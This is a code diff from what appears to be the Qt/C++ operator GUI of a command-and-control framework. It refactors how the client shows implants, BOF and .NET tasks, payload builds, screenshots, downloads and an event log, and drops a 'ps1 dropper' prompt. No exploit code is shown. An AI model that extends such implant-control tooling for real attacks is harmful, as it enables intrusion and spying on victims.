+    // old code repeated the debug line on every cell click — audit §7.4).
+    if (m_lastRows.value(lib.table, -1) == row) {
+        return;
+    }
+    m_lastRows.insert(lib.table, row);
     const QJsonObject record = selectedArtifactRecord(lib.table);
     if (record.isEmpty()) {
         return;
     }
-    const QString id =
-        QString::number(record.value(QStringLiteral("id")).toDouble(), 'f', 0);
+    const QString id = QString::number(jsonId(record.value(QStringLiteral("id"))));
     appendConsole(QStringLiteral("%1 %2: %3 (%4 bytes, sha256 %5) — run with %6")
                       .arg(lib.commandWord, id,
                            record.value(QStringLiteral("name")).toString(),
-                           QString::number(record.value(QStringLiteral("size")).toDouble(),
-                                           'f', 0),
+                           QString::number(jsonId(record.value(QStringLiteral("size")))),
                            record.value(QStringLiteral("sha256")).toString(),
                            lib.runHint.arg(id)),
                   kLogDebug);
@@ -4718,7 +6169,7 @@ void MainWindow::showBofsMenu(const QPoint &pos)
     // shared delete/run flows target the right record.
     m_bofsTable->setCurrentCell(item->row(), 0);
     const QJsonObject record = selectedArtifactRecord(m_bofsTable);
-    const qint64 id = static_cast<qint64>(record.value(QStringLiteral("id")).toDouble());
+    const qint64 id = jsonId(record.value(QStringLiteral("id")));
 
     QMenu menu(this);
     auto *infoAction = menu.addAction(QStringLiteral("Info"));
@@ -4792,8 +6243,8 @@ void MainWindow::showBofInfo(const QJsonObject &info)
             << QStringList{QStringLiteral("Name"), name}
             << QStringList{QStringLiteral("Size"),
                            QStringLiteral("%1 (%2)")
-                               .arg(humanSize(static_cast<qint64>(bof.value(QStringLiteral("size")).toDouble())),
-                                    exactBytesText(static_cast<qint64>(bof.value(QStringLiteral("size")).toDouble())))}
+                               .arg(humanSize(jsonId(bof.value(QStringLiteral("size")))),
+                                    exactBytesText(jsonId(bof.value(QStringLiteral("size")))))}
             << QStringList{QStringLiteral("Created"), bof.value(QStringLiteral("created_at")).toString()}
             << QStringList{QStringLiteral("SHA256"), bof.value(QStringLiteral("sha256")).toString()};
     if (coff.value(QStringLiteral("valid")).toBool()) {
@@ -4921,7 +6372,8 @@ void MainWindow::runSelectedBof()
     auto *form = new QFormLayout;
     auto *fileLabel = new QLabel(QStringLiteral("%1  (#%2)")
                                      .arg(record.value(QStringLiteral("name")).toString(),
-                                          QString::number(record.value(QStringLiteral("id")).toDouble(), 'f', 0)));
+                                          QString::number(jsonId(record.value(QStringLiteral("id"))))));
+    fileLabel->setTextFormat(Qt::PlainText); // stored names are not HTML-safe (§6.10)
     fileLabel->setTextInteractionFlags(Qt::TextSelectableByMouse);
     fileLabel->setWordWrap(true);
     form->addRow(QStringLiteral("Object"), fileLabel);
@@ -4961,8 +6413,12 @@ void MainWindow::runSelectedBof()
     if (agentId != m_selectedAgentId) {
         selectAgentRow(agentId);
         if (selectedAgentId() != agentId) {
+            // Not in the cached table: ask for a refresh and say so —
+            // the id may be valid but not cached yet (audit §6.4).
             scheduleAgentRefresh();
-            showStatusMessage(QStringLiteral("unknown agent '%1'").arg(agentId),
+            showStatusMessage(QStringLiteral("agent '%1' not in the table — "
+                                             "list refreshed, try again")
+                                  .arg(agentId),
                               kStatusGuardMs);
             return;
         }
@@ -5019,7 +6475,7 @@ void MainWindow::showDotnetsMenu(const QPoint &pos)
     // shared delete/run flows target the right record.
     m_dotnetsTable->setCurrentCell(item->row(), 0);
     const QJsonObject record = selectedArtifactRecord(m_dotnetsTable);
-    const qint64 id = static_cast<qint64>(record.value(QStringLiteral("id")).toDouble());
+    const qint64 id = jsonId(record.value(QStringLiteral("id")));
 
     QMenu menu(this);
     auto *infoAction = menu.addAction(QStringLiteral("Info"));
@@ -5045,7 +6501,7 @@ void MainWindow::showDotnetInfo(const QJsonObject &info)
     const QJsonObject dotnet = info.value(QStringLiteral("dotnet")).toObject();
     const QJsonObject pe = info.value(QStringLiteral("pe")).toObject();
     const QString name = dotnet.value(QStringLiteral("name")).toString();
-    const qint64 id = static_cast<qint64>(dotnet.value(QStringLiteral("id")).toDouble());
+    const qint64 id = jsonId(dotnet.value(QStringLiteral("id")));
 
     QDialog dialog(this);
     dialog.setObjectName(QStringLiteral("dotnetInfoDialog"));
@@ -5099,8 +6555,8 @@ void MainWindow::showDotnetInfo(const QJsonObject &info)
                                : dotnet.value(QStringLiteral("dotnet_version")).toString()}
             << QStringList{QStringLiteral("Size"),
                            QStringLiteral("%1 (%2)")
-                               .arg(humanSize(static_cast<qint64>(dotnet.value(QStringLiteral("size")).toDouble())),
-                                    exactBytesText(static_cast<qint64>(dotnet.value(QStringLiteral("size")).toDouble())))}
+                               .arg(humanSize(jsonId(dotnet.value(QStringLiteral("size")))),
+                                    exactBytesText(jsonId(dotnet.value(QStringLiteral("size")))))}
             << QStringList{QStringLiteral("Created"), dotnet.value(QStringLiteral("created_at")).toString()}
             << QStringList{QStringLiteral("SHA256"), dotnet.value(QStringLiteral("sha256")).toString()};
     if (pe.value(QStringLiteral("valid")).toBool()) {
@@ -5236,8 +6692,9 @@ void MainWindow::runSelectedDotnet()
     const QString version = record.value(QStringLiteral("dotnet_version")).toString();
     auto *fileLabel = new QLabel(QStringLiteral("%1  (%2, .NET %3)")
                                      .arg(record.value(QStringLiteral("name")).toString(),
-                                          QString::number(record.value(QStringLiteral("id")).toDouble(), 'f', 0),
+                                          QString::number(jsonId(record.value(QStringLiteral("id")))),
                                           version.isEmpty() ? QStringLiteral("version unknown") : version));
+    fileLabel->setTextFormat(Qt::PlainText); // stored names are not HTML-safe (§6.10)
     fileLabel->setTextInteractionFlags(Qt::TextSelectableByMouse);
     fileLabel->setWordWrap(true);
     form->addRow(QStringLiteral("File"), fileLabel);
@@ -5288,8 +6745,12 @@ void MainWindow::runSelectedDotnet()
     if (agentId != m_selectedAgentId) {
         selectAgentRow(agentId);
         if (selectedAgentId() != agentId) {
+            // Not in the cached table: ask for a refresh and say so —
+            // the id may be valid but not cached yet (audit §6.4).
             scheduleAgentRefresh();
-            showStatusMessage(QStringLiteral("unknown agent '%1'").arg(agentId),
+            showStatusMessage(QStringLiteral("agent '%1' not in the table — "
+                                             "list refreshed, try again")
+                                  .arg(agentId),
                               kStatusGuardMs);
             return;
         }
@@ -5399,6 +6860,17 @@ void MainWindow::onWsEvent(const QJsonObject &event)
                type == QLatin1String("task_dispatched")) {
         const QJsonObject task = event.value(QStringLiteral("task")).toObject();
         const QString taskAgent = task.value(QStringLiteral("agent_id")).toString();
+        // Files-tab listings correlate by task id from the first
+        // announcement (audit §6.12) — the hub event usually beats the
+        // REST creation reply, and both register the same id.
+        if (task.value(QStringLiteral("type")).toString() ==
+            QLatin1String("enum_dir")) {
+            m_filesBrowser->noteEnumDirTask(
+                taskAgent, jsonId(task.value(QStringLiteral("id"))),
+                task.value(QStringLiteral("args")).toObject()
+                    .value(QStringLiteral("path"))
+                    .toString());
+        }
         // Console-dispatched commands are echoed as they are typed; skip the
         // generic line so the console reads like a beacon session. TimeLoop
         // iterations carry the args.loop tag — their [loop i/N] result line
@@ -5408,8 +6880,7 @@ void MainWindow::onWsEvent(const QJsonObject &event)
             appendAgentLog(taskAgent,
                           QStringLiteral("event: %1 — task %2 (%3)")
                               .arg(type,
-                                   QString::number(task.value(QStringLiteral("id")).toDouble(),
-                                                         'f', 0),
+                                   QString::number(jsonId(task.value(QStringLiteral("id")))),
                                    task.value(QStringLiteral("type")).toString()),
                           kLogDebug);
         }
@@ -5429,8 +6900,7 @@ void MainWindow::onWsEvent(const QJsonObject &event)
         if (!fromConsole && !isLoop) {
             appendAgentLog(taskAgent,
                           QStringLiteral("event: task %1 (%2) completed")
-                              .arg(QString::number(task.value(QStringLiteral("id")).toDouble(),
-                                                    'f', 0),
+                              .arg(QString::number(jsonId(task.value(QStringLiteral("id")))),
                                    task.value(QStringLiteral("type")).toString()),
                           kLogDebug);
         }
@@ -5438,22 +6908,74 @@ void MainWindow::onWsEvent(const QJsonObject &event)
         // implant's file tree, ps its process snapshot, and a new capture
         // refreshes its gallery — even while another implant is on screen
         // (the data waits in that agent's cache until it is selected).
+        // The task's OWN status gates every feed (audit §2.3): a failed
+        // enumeration/snapshot must not overwrite good state, and the
+        // failed fetch's pending state is cleared so it can be retried.
         const QString taskType = task.value(QStringLiteral("type")).toString();
         const QJsonObject resultObj = result.toObject();
+        const QString taskStatus = task.value(QStringLiteral("status")).toString();
+        const bool taskFailed = taskStatus == QLatin1String("failed");
+        const qint64 taskId = jsonId(task.value(QStringLiteral("id")));
+        // A successful cd moves the beacon's working directory — remember
+        // it per agent and show it in the prompt, Cobalt Strike style.
+        // This runs for EVERY completion (not just console-dispatched
+        // ones), so a cd issued by another client updates this client's
+        // prompt too (audit §3.2), and the Files tab's cached session cwd
+        // is invalidated so relative entries/deletes re-anchor (audit
+        // §6.12).
+        if (taskType == QLatin1String("cd") && !taskFailed) {
+            const QString path =
+                task.value(QStringLiteral("args")).toObject()
+                    .value(QStringLiteral("path"))
+                    .toString();
+            if (!path.isEmpty()) {
+                m_agentCwd.insert(taskAgent, path);
+                m_filesBrowser->noteCwdChange(taskAgent, path);
+                if (taskAgent == m_selectedAgentId) {
+                    m_commandCwd = path;
+                    updateCommandPrompt();
+                }
+            }
+        }
         if (taskType == QLatin1String("enum_dir")) {
-            const QString summary = m_filesBrowser->ingestResult(
-                taskAgent, resultObj.value(QStringLiteral("stdout")).toString());
-            if (!summary.isEmpty()) {
-                appendAgentLog(taskAgent, summary);
+            const QString requestedPath =
+                task.value(QStringLiteral("args")).toObject()
+                    .value(QStringLiteral("path"))
+                    .toString();
+            if (taskFailed) {
+                m_filesBrowser->failFetch(taskAgent, taskId, requestedPath);
+            } else {
+                const QString summary = m_filesBrowser->ingestResult(
+                    taskAgent, taskId,
+                    resultObj.value(QStringLiteral("stdout")).toString());
+                if (!summary.isEmpty()) {
+                    appendAgentLog(taskAgent, summary);
+                }
             }
         } else if (taskType == QLatin1String("ps")) {
-            m_processTree->ingestPs(
-                taskAgent, resultObj.value(QStringLiteral("stdout")).toString());
+            if (!taskFailed) {
+                // A failed/truncated ps must not replace the last good
+                // snapshot (audit §2.3/§6.12).
+                m_processTree->ingestPs(
+                    taskAgent, resultObj.value(QStringLiteral("stdout")).toString());
+            }
         } else if (taskType == QLatin1String("screenshot")) {
-            // A new capture landed: refetch the whole gallery so the cache
-            // (and the tab, when this implant is on screen) shows every
-            // shot, newest first, server-side order.
-            m_api.listScreenshots(taskAgent);
+            if (!taskFailed) {
+                // Incremental gallery insert (audit §5.1): the completion
+                // event already carries the capture, so the whole gallery
+                // no longer needs a refetch per screenshot. The refetch
+                // remains the fallback for events without the bytes.
+                const QString dataB64 =
+                    resultObj.value(QStringLiteral("data_b64")).toString();
+                if (!dataB64.isEmpty()) {
+                    m_screenshotsViewer->addShot(
+                        taskAgent, taskId,
+                        task.value(QStringLiteral("completed_at")).toString(),
+                        dataB64);
+                } else {
+                    m_api.listScreenshots(taskAgent);
+                }
+            }
         } else if (taskType == QLatin1String("download") ||
                    (taskType == QLatin1String("bof") &&
                     !resultObj.value(QStringLiteral("data_b64")).isNull())) {
@@ -5462,7 +6984,9 @@ void MainWindow::onWsEvent(const QJsonObject &event)
             // when a file landed) is in the server's `downloads` table:
             // refetch the whole list so the cache (and the tab, when this
             // implant is on screen) shows every download, newest first.
-            m_api.listDownloads(taskAgent);
+            if (!taskFailed) {
+                m_api.listDownloads(taskAgent);
+            }
         } else if (taskType == QLatin1String("del")) {
             // The file (or empty dir) is gone on the implant: drop it
             // from the Files tab's cached tree so the list stops showing
@@ -5500,8 +7024,7 @@ void MainWindow::onWsEvent(const QJsonObject &event)
                 QTableWidgetItem *current = m_tasksTable->currentItem();
                 if (current &&
                     current->data(Qt::UserRole).toString() ==
-                        QString::number(task.value(QStringLiteral("id")).toDouble(),
-                                        'f', 0)) {
+                        QString::number(jsonId(task.value(QStringLiteral("id"))))) {
                     showTaskResult(task, result, false);
                 }
             }
@@ -5519,29 +7042,21 @@ void MainWindow::onWsEvent(const QJsonObject &event)
         const QJsonObject payload = event.value(QStringLiteral("payload")).toObject();
         // The REST "payload N building" confirmation already shows at Info.
         appendConsole(QStringLiteral("event: payload %1 building for agent %2")
-                          .arg(QString::number(payload.value(QStringLiteral("id")).toDouble(),
-                                               'f', 0))
+                          .arg(QString::number(jsonId(payload.value(QStringLiteral("id")))))
                           .arg(payload.value(QStringLiteral("agent_id")).toString()),
                       kLogDebug);
         schedulePayloadRefresh();
     } else if (type == QLatin1String("payload_ready")) {
         const QJsonObject payload = event.value(QStringLiteral("payload")).toObject();
-        const QString idText = QString::number(payload.value(QStringLiteral("id")).toDouble(),
-                                               'f', 0);
+        const QString idText = QString::number(jsonId(payload.value(QStringLiteral("id"))));
         appendConsole(QStringLiteral("event: payload %1 ready (%2 bytes)")
                           .arg(idText)
-                          .arg(QString::number(payload.value(QStringLiteral("size")).toDouble(),
-                                               'f', 0)));
-        if (payload.value(QStringLiteral("artifact")).toString() == QLatin1String("ps1")) {
-            appendConsole(QStringLiteral("ps1 dropper ready — download and run it on "
-                                         "the target (the implant is embedded)"));
-        }
+                          .arg(QString::number(jsonId(payload.value(QStringLiteral("size"))))));
         schedulePayloadRefresh();
     } else if (type == QLatin1String("payload_failed")) {
         const QJsonObject payload = event.value(QStringLiteral("payload")).toObject();
         appendConsole(QStringLiteral("event: payload %1 FAILED")
-                          .arg(QString::number(payload.value(QStringLiteral("id")).toDouble(),
-                                               'f', 0)));
+                          .arg(QString::number(jsonId(payload.value(QStringLiteral("id"))))));
         const QString log = payload.value(QStringLiteral("log")).toString();
         if (!log.isEmpty()) {
             appendConsole(log);
@@ -5637,7 +7152,7 @@ static void formatSharedEventRow(const QString &kind, const QJsonObject &fields,
         idValue = fields.value(QStringLiteral("task_id"));
     }
     const QString type = fields.value(QStringLiteral("type")).toString();
-    details = QStringLiteral("task %1").arg(QString::number(idValue.toDouble(), 'f', 0));
+    details = QStringLiteral("task %1").arg(QString::number(jsonId(idValue)));
     if (!type.isEmpty()) {
         details += QStringLiteral(" (%1)").arg(type);
     }
@@ -5647,14 +7162,55 @@ static void formatSharedEventRow(const QString &kind, const QJsonObject &fields,
     }
 }
 
+// Normalized server/event identity for reconnect dedup (audit §1.4):
+// the kinds BOTH the live hub feed and the persisted audit history
+// carry get a key both feeds build the same way, so a re-seed skips
+// rows the buffer already holds. Kinds only one feed carries get an
+// empty key (nothing to dedup against).
+static QString eventDedupKey(const QString &type, const QJsonObject &event)
+{
+    if (type == QLatin1String("user_login") ||
+        type == QLatin1String("user_login_failed")) {
+        // The hub event carries username/ip at the top level and its
+        // own "at"; the audit row nests the fields and carries
+        // created_at — both timestamps are the server's zero-fraction
+        // UTC RFC3339, so the keys compare equal.
+        return QStringLiteral("auth|%1|%2|%3")
+            .arg(event.value(QStringLiteral("at")).toString(),
+                 event.value(QStringLiteral("username")).toString(),
+                 event.value(QStringLiteral("ip")).toString());
+    }
+    if (type == QLatin1String("task_complete")) {
+        const QJsonObject task = event.value(QStringLiteral("task")).toObject();
+        return QStringLiteral("tasks|%1|%2")
+            .arg(QString::number(jsonId(task.value(QStringLiteral("id")))),
+                 task.value(QStringLiteral("status")).toString());
+    }
+    return QString();
+}
+
 // Maps one hub broadcast onto an Event log row. Everything the server
 // emits has a human label here; unknown types fall back to the raw JSON
 // so no event is ever swallowed.
 void MainWindow::recordServerEvent(const QJsonObject &event)
 {
     const QString type = event.value(QStringLiteral("type")).toString();
-    const QString stamp =
+    // The event's OWN timestamp when the hub carries one (audit §7.4:
+    // arrival time can misorder a backlog); the server writes UTC
+    // RFC3339, so it is converted to local time and carries the date
+    // whenever the event is not from today.
+    QString stamp =
         QDateTime::currentDateTime().toString(QStringLiteral("HH:mm:ss"));
+    const QDateTime at =
+        QDateTime::fromString(event.value(QStringLiteral("at")).toString(),
+                              Qt::ISODate);
+    if (at.isValid()) {
+        const QDateTime local = at.toLocalTime();
+        const QDateTime today = QDateTime::currentDateTime();
+        stamp = local.date() == today.date()
+                    ? local.toString(QStringLiteral("HH:mm:ss"))
+                    : local.toString(QStringLiteral("yyyy-MM-dd HH:mm:ss"));
+    }
 
     // Display-name helpers: resolve cached ids to names where we have
     // them (the caches lag a refresh behind; the raw id is the fallback).
@@ -5687,7 +7243,7 @@ void MainWindow::recordServerEvent(const QJsonObject &event)
         return id;
     };
     auto taskId = [](const QJsonObject &task) {
-        return QString::number(task.value(QStringLiteral("id")).toDouble(), 'f', 0);
+        return QString::number(jsonId(task.value(QStringLiteral("id"))));
     };
 
     QString category = QStringLiteral("system");
@@ -5791,8 +7347,7 @@ void MainWindow::recordServerEvent(const QJsonObject &event)
         label = QStringLiteral("payload building");
         const QJsonObject payload = event.value(QStringLiteral("payload")).toObject();
         details = QStringLiteral("payload %1 (%2 %3) building")
-                      .arg(QString::number(payload.value(QStringLiteral("id")).toDouble(),
-                                           'f', 0),
+                      .arg(QString::number(jsonId(payload.value(QStringLiteral("id")))),
                            payload.value(QStringLiteral("artifact")).toString(),
                            payload.value(QStringLiteral("arch")).toString());
     } else if (type == QLatin1String("payload_ready")) {
@@ -5800,24 +7355,21 @@ void MainWindow::recordServerEvent(const QJsonObject &event)
         label = QStringLiteral("payload ready");
         const QJsonObject payload = event.value(QStringLiteral("payload")).toObject();
         details = QStringLiteral("payload %1 ready (%2 bytes)")
-                      .arg(QString::number(payload.value(QStringLiteral("id")).toDouble(),
-                                           'f', 0),
-                           QString::number(payload.value(QStringLiteral("size")).toDouble(),
-                                           'f', 0));
+                      .arg(QString::number(jsonId(payload.value(QStringLiteral("id")))),
+                           QString::number(jsonId(payload.value(QStringLiteral("size")))));
     } else if (type == QLatin1String("payload_failed")) {
         category = QStringLiteral("payloads");
         label = QStringLiteral("payload failed");
         bad = true;
         const QJsonObject payload = event.value(QStringLiteral("payload")).toObject();
         details = QStringLiteral("payload %1 build failed")
-                      .arg(QString::number(payload.value(QStringLiteral("id")).toDouble(),
-                                           'f', 0));
+                      .arg(QString::number(jsonId(payload.value(QStringLiteral("id")))));
     } else if (type == QLatin1String("payload_deleted")) {
         category = QStringLiteral("payloads");
         label = QStringLiteral("payload deleted");
         details = QStringLiteral("payload %1 removed")
                       .arg(QString::number(
-                          event.value(QStringLiteral("payload_id")).toDouble(), 'f', 0));
+                          jsonId(event.value(QStringLiteral("payload_id")))));
     } else if (type == QLatin1String("hosting_updated")) {
         category = QStringLiteral("payloads");
         label = QStringLiteral("payload hosting updated");
@@ -5827,7 +7379,7 @@ void MainWindow::recordServerEvent(const QJsonObject &event)
         // falls back to the connected host) — same form as the console.
         const QString bind = hosting.value(QStringLiteral("bind")).toString().trimmed();
         const QString endpoint = bind.isEmpty()
-            ? hostingReachableHost(hosting, m_host)
+            ? hostingReachableHost(hosting, m_baseUrl.host())
             : bind;
         const int port = hosting.value(QStringLiteral("port")).toInt();
         if (!bindError.isEmpty()) {
@@ -5856,27 +7408,53 @@ void MainWindow::recordServerEvent(const QJsonObject &event)
                              bad);
     } else {
         // Unknown hub event: keep it visible as compact JSON rather than
-        // dropping it on the floor.
-        details = QString::fromLatin1(
+        // dropping it on the floor. QJsonDocument::toJson returns UTF-8
+        // (audit §7.4: fromLatin1 garbled every non-ASCII name/detail).
+        details = QString::fromUtf8(
                       QJsonDocument(event).toJson(QJsonDocument::Compact))
                       .left(400);
     }
 
-    appendEventLog(stamp, category, label, agentId, details, bad);
+    appendEventLog(stamp, category, label, agentId, details, bad,
+                   eventDedupKey(type, event));
 }
 
 // Appends one event. The buffer is capped (oldest dropped); a dropped
 // entry that was on screen also leaves the table, so the two stay in
 // sync. Appends incrementally when the entry matches the current filter
 // (a full rebuild would re-render thousands of rows per check-in).
+// *dedupKey* is the row's server/event identity: a row whose key is
+// already buffered is skipped (the reconnect history re-seed relies on
+// this — audit §1.4). While a history fetch is in flight, live rows
+// queue behind it instead of racing the seed.
 void MainWindow::appendEventLog(const QString &time, const QString &category,
                                 const QString &label, const QString &agentId,
-                                const QString &details, bool bad)
+                                const QString &details, bool bad,
+                                const QString &dedupKey)
 {
-    const EventEntry entry{time, category, label, agentId, details, bad};
+    if (m_seedingEvents) {
+        EventEntry entry{time, category, label, agentId, details, bad,
+                         dedupKey};
+        m_seededLiveEvents.append(entry);
+        while (m_seededLiveEvents.size() > kEventLogEntries) {
+            m_seededLiveEvents.removeFirst();
+        }
+        return;
+    }
+    if (!dedupKey.isEmpty() && m_eventKeys.contains(dedupKey)) {
+        return; // the buffer already carries this event
+    }
+    const EventEntry entry{time, category, label, agentId, details, bad,
+                           dedupKey};
     m_eventLog.append(entry);
+    if (!dedupKey.isEmpty()) {
+        m_eventKeys.insert(dedupKey);
+    }
     while (m_eventLog.size() > kEventLogEntries) {
         const EventEntry dropped = m_eventLog.takeFirst();
+        if (!dropped.dedupKey.isEmpty()) {
+            m_eventKeys.remove(dropped.dedupKey);
+        }
         const QString filter = m_eventFilterBox->currentData().toString();
         if ((filter.isEmpty() || filter == dropped.category) &&
             m_eventLogTable->rowCount() > 0) {
@@ -5946,16 +7524,29 @@ void MainWindow::renderEventLog()
 void MainWindow::clearEventLog()
 {
     m_eventLog.clear();
+    m_eventKeys.clear();
+    m_seededLiveEvents.clear();
     m_eventLogTable->setRowCount(0);
 }
 
 // Seeds the tab from the server's persisted audit rows (fetched on
-// connect): logins and task completions that happened before this client
-// came up. The rows arrive newest-first; they are appended oldest-first
-// so the tab reads chronologically. Live events stream in over the hub
-// from here on.
+// connect and on every hub reconnect): logins and task completions that
+// happened before this client came up. The rows arrive newest-first;
+// they are appended oldest-first so the tab reads chronologically. This
+// is a FRESH seed — the buffer is cleared first, so a manual reconnect
+// (File → Connect) re-seeds instead of appending a second copy of the
+// same history (audit §1.4). Live rows that arrived while the fetch was
+// in flight queue behind it and flush after, deduped against the seed.
 void MainWindow::onEventsReceived(const QJsonArray &events)
 {
+    m_eventLog.clear();
+    m_eventKeys.clear();
+    m_eventLogTable->setRowCount(0);
+    // The seed rows go straight into the buffer (the live-event queue
+    // would otherwise swallow them).
+    m_seedingEvents = false;
+
+    const QDateTime today = QDateTime::currentDateTime();
     for (int i = events.size() - 1; i >= 0; --i) {
         const QJsonObject event = events.at(i).toObject();
         const QString kind = event.value(QStringLiteral("kind")).toString();
@@ -5964,23 +7555,38 @@ void MainWindow::onEventsReceived(const QJsonArray &events)
         const QDateTime when =
             QDateTime::fromString(event.value(QStringLiteral("created_at")).toString(),
                                   Qt::ISODate);
-        const QString stamp =
-            when.isValid() ? when.toLocalTime().toString(QStringLiteral("HH:mm:ss"))
-                           : QStringLiteral("--:--:--");
+        // Local time, with the date whenever the row is not from today
+        // (audit §6.6: a bare time-of-day makes multi-day audit output
+        // ambiguous).
+        QString stamp = QStringLiteral("--:--:--");
+        if (when.isValid()) {
+            const QDateTime local = when.toLocalTime();
+            stamp = local.date() == today.date()
+                        ? local.toString(QStringLiteral("HH:mm:ss"))
+                        : local.toString(QStringLiteral("yyyy-MM-dd HH:mm:ss"));
+        }
 
         QString category = QStringLiteral("system");
         QString label = kind;
         QString details;
         bool bad = false;
+        // The dedup key both feeds build for the SAME event (see
+        // eventDedupKey): live rows already buffered for these kinds are
+        // skipped below.
+        QString dedupKey;
 
         if (kind == QLatin1String("user_login") ||
             kind == QLatin1String("user_login_failed")) {
-            // One formatter for the kinds both feeds carry (plan §4.1):
-            // the audit payload nests the same username/ip fields the
-            // hub event puts at the top level.
+            // One formatter for the kinds both feeds carry (plan
+            // §4.1): the audit payload nests the same username/ip fields
+            // the hub event puts at the top level.
             agentId.clear();
             formatSharedEventRow(kind, payload, QString(), category, label,
                                  details, bad);
+            dedupKey = QStringLiteral("auth|%1|%2|%3")
+                           .arg(event.value(QStringLiteral("created_at")).toString(),
+                                payload.value(QStringLiteral("username")).toString(),
+                                payload.value(QStringLiteral("ip")).toString());
         } else if (kind == QLatin1String("task_complete")) {
             // Same formatter as the live feed, short form: the audit row
             // persists just task_id + status, so the type/agent clauses
@@ -5988,20 +7594,38 @@ void MainWindow::onEventsReceived(const QJsonArray &events)
             // the Agent column from the row's agent_id).
             formatSharedEventRow(kind, payload, QString(), category, label,
                                  details, bad);
+            dedupKey = QStringLiteral("tasks|%1|%2")
+                           .arg(QString::number(
+                                    jsonId(payload.value(QStringLiteral("task_id")))))
+                           .arg(payload.value(QStringLiteral("status")).toString());
         } else if (kind == QLatin1String("orphan_result")) {
             category = QStringLiteral("tasks");
             label = QStringLiteral("orphan result");
             details = QStringLiteral("result for task %1 (already finished or unknown)")
-                          .arg(QString::number(payload.value(QStringLiteral("task_id"))
-                                                   .toDouble(),
-                                               'f', 0));
+                          .arg(QString::number(
+                              jsonId(payload.value(QStringLiteral("task_id")))));
+            dedupKey = QStringLiteral("tasks|orphan|%1")
+                           .arg(QString::number(
+                               jsonId(payload.value(QStringLiteral("task_id")))));
         } else {
-            details = QString::fromLatin1(
+            // QJsonDocument::toJson returns UTF-8 (audit §7.4).
+            details = QString::fromUtf8(
                           QJsonDocument(payload).toJson(QJsonDocument::Compact))
                           .left(400);
         }
-        appendEventLog(stamp, category, label, agentId, details, bad);
+        appendEventLog(stamp, category, label, agentId, details, bad, dedupKey);
     }
+
+    // Flush the live rows that queued behind the fetch: the dedup check
+    // skips the ones the seed already carries.
+    const QList<EventEntry> queued = m_seededLiveEvents;
+    m_seededLiveEvents.clear();
+    m_seedingEvents = false; // the flush goes straight into the buffer
+    for (const EventEntry &entry : queued) {
+        appendEventLog(entry.time, entry.category, entry.label, entry.agentId,
+                       entry.details, entry.bad, entry.dedupKey);
+    }
+    renderEventLog();
 }
 
 // ------------------------------------------------------------------- console
@@ -6009,9 +7633,11 @@ void MainWindow::onEventsReceived(const QJsonArray &events)
 // The named API-error notification (plan §3.1): every apiError lands
 // here — the console line and the bad event-log row are the persistent
 // record, the transient status repeats the server's text at the linger
-// tier (kStatusErrorMs). Operation context stays out of the message
-// itself: the apiError signal carries only the failure text, and
-// prefixing it at the call sites would need request/response plumbing.
+// tier (kStatusErrorMs). The message itself carries the failing
+// request's context ("GET /api/v1/agents: HTTP 404: ...") so concurrent
+// background requests stay distinguishable (audit §6.9). Auth/transport
+// failures also flag the connection label: the hub can be green while
+// REST is unauthorized (audit §6.9).
 void MainWindow::onApiError(const QString &message)
 {
     appendConsole(QStringLiteral("API error: %1").arg(message));
@@ -6019,6 +7645,23 @@ void MainWindow::onApiError(const QString &message)
                    QStringLiteral("system"), QStringLiteral("API error"), QString(),
                    message, /*bad=*/true);
     showStatusMessage(message, kStatusErrorMs);
+    if (message.contains(QLatin1String("HTTP 401")) ||
+        message.contains(QLatin1String("HTTP 403"))) {
+        m_restError = true;
+        updateConnLabel();
+    }
+}
+
+// One client-side Event log row (saves, upload validation failures): the
+// persistent record the console-only lines were missing (audit §6.9).
+// The console buffer on screen is NOT a safe home for these — with an
+// implant selected, the general log is hidden behind it — so the event
+// log (its own tab, always reachable) carries the lasting trace.
+void MainWindow::recordClientEvent(const QString &label,
+                                   const QString &details, bool bad)
+{
+    appendEventLog(QDateTime::currentDateTime().toString(QStringLiteral("HH:mm:ss")),
+                   QStringLiteral("system"), label, QString(), details, bad);
 }
 
 void MainWindow::appendConsole(const QString &line, int level)
@@ -6028,9 +7671,12 @@ void MainWindow::appendConsole(const QString &line, int level)
     while (m_generalLog.size() > kConsoleBufferLines) {
         m_generalLog.removeFirst();
     }
-    // General events are only visible while no implant is selected.
+    // General events are only visible while no implant is selected. When
+    // they ARE the buffer on screen, append incrementally instead of a
+    // full-document rebuild (audit §6.11: the rebuild-per-append was
+    // O(n) per line over a 2000-line buffer).
     if (m_selectedAgentId.isEmpty()) {
-        renderConsole();
+        appendConsoleLineVisible(level, line, stamp);
     }
 }
 
@@ -6054,9 +7700,32 @@ void MainWindow::appendAgentLogAt(const QString &agentId, const QString &stamp,
     while (buffer.size() > kConsoleBufferLines) {
         buffer.removeFirst();
     }
-    // Only re-render when this implant's log is the one on screen.
+    // Only re-render when this implant's log is the one on screen — and
+    // incrementally when it is (audit §6.11), with the same tail-follow
+    // and level-filter rules as renderConsole().
     if (agentId == m_selectedAgentId) {
-        renderConsole();
+        appendConsoleLineVisible(level, line, stamp);
+    }
+}
+
+// Incremental console append for the buffer currently on screen: the
+// line goes straight into the widget (with renderConsole's scroll and
+// level rules), skipping the full-document rebuild. A level that the
+// current filter hides appends nothing and needs no rebuild.
+void MainWindow::appendConsoleLineVisible(int level, const QString &line,
+                                          const QString &stamp)
+{
+    if (level < m_logLevel) {
+        return; // filtered out: the buffer holds it, the widget does not
+    }
+    QScrollBar *bar = m_console->verticalScrollBar();
+    const int offset = bar->value();
+    const bool followTail = bar->maximum() - bar->value() <= 4;
+    m_console->appendPlainText(stamp + QStringLiteral("  ") + line);
+    if (followTail) {
+        bar->setValue(bar->maximum());
+    } else {
+        bar->setValue(offset);
     }
 }
 
@@ -6073,9 +7742,17 @@ void MainWindow::onAgentSession(const QString &agentId, const QJsonObject &sessi
     }
     const bool selected = agentId == m_selectedAgentId;
 
-    // Console transcript, oldest first. The record's timestamps replace
-    // "now" so the replayed log reads like the original session.
+    // Console transcript, oldest first. The record is the authoritative
+    // transcript (the server persists the live lines as they happen), so
+    // it REPLACES the buffer instead of appending after newer live lines
+    // (audit §3.1: the old append could interleave history after live
+    // output and duplicate a dispatch/result pair). Rendering is batched:
+    // one rebuild at the end, not one full-document rebuild per replayed
+    // line (the old path was O(n²) for up to 2000 entries).
     const QJsonArray console = session.value(QStringLiteral("console")).toArray();
+    QList<LogEntry> replayed;
+    replayed.reserve(static_cast<int>(console.size()));
+    const QDateTime today = QDateTime::currentDateTime();
     for (const QJsonValue &value : console) {
         const QJsonObject entry = value.toObject();
         const QString text = entry.value(QStringLiteral("text")).toString();
